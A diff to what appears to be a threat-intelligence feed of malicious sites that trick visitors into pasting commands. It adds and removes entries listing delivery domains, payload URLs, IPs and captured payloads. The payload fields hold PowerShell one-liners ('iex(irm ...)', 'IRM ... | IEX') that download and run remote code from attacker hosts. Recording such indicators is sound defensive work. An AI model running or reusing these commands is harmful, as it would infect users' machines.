@@ -1,5 +1,36 @@
 [
   {
+    "UrlDomain": "www.heenacreation.co.in",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "103.133.215.148"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29948418",
+        "Type": "Reference"
+      },
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxhj2gf801d20omlrnrnekb2",
+    "ScannedAt": "2026-12-10T12:22:59.206000+00:00"
+  },
+  {
     "UrlDomain": "www.krishnahaveli.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -8014,25 +8045,5 @@
     ],
     "ReportId": "cmxeqrlac069o0omls1r8x78e",
     "ScannedAt": "2026-12-08T13:35:10.779000+00:00"
-  },
-  {
-    "UrlDomain": "learn.microsoft.com.laksheyhooda.com",
-    "DeliveryUrl": [
-      "fastly.jsdelivr.net"
-    ],
-    "PayloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
-      "https://fastly.jsdelivr.net/g"
-    ],
-    "IP": [
-      "31.170.165.200"
-    ],
-    "Related": [],
-    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
-    "ResolvedDownloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
-    ],
-    "ReportId": "cmxenk2x0064f0omllbh1s292",
-    "ScannedAt": "2026-12-08T12:05:21.473000+00:00"
   }
 ]
